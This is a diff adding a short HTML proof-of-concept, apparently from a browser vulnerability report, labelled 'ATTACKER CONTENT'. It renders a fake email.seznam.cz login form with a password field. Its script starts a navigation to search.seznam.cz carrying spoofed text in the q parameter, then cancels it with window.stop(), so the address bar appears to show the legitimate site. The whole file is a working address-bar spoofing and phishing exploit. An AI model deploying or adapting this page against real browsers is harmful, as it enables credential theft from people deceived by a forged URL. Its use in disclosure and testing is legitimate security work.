@@ -1,0 +1,20 @@
+<!DOCTYPE html>
+<html><head><meta charset="utf-8"><title>combo</title></head>
+<body style="font-family:sans-serif;background:#fff;margin:0">
+<div style="border:8px solid red;padding:20px">
+  <h2 style="color:#c00;margin-top:0">email.seznam.cz — přihlášení</h2>
+  <p style="font-size:14px">ATTACKER CONTENT (combo PoC). Clock: <span id="clk"></span></p>
+  <input placeholder="Jméno" style="padding:8px"><br><br>
+  <input type="password" placeholder="Heslo" style="padding:8px">
+</div>
+<script>
+var SPOOF_TEXT = 'email.seznam.cz/prihlaseni?id=1';   // any text you want in the bar
+setInterval(function(){ document.getElementById('clk').textContent = new Date().toISOString(); }, 500);
+setTimeout(function(){
+  // pending nav to search.seznam.cz?q=<spoof text>: the bar reflects the q
+  // parameter (F4) once _actualUrl adopts it (F11); stop() cancels the commit
+  location.href = 'https://search.seznam.cz/?q=' + encodeURIComponent(SPOOF_TEXT);
+  setTimeout(function(){ window.stop(); }, 250);
+}, 1500);
+</script>
+</body></html>
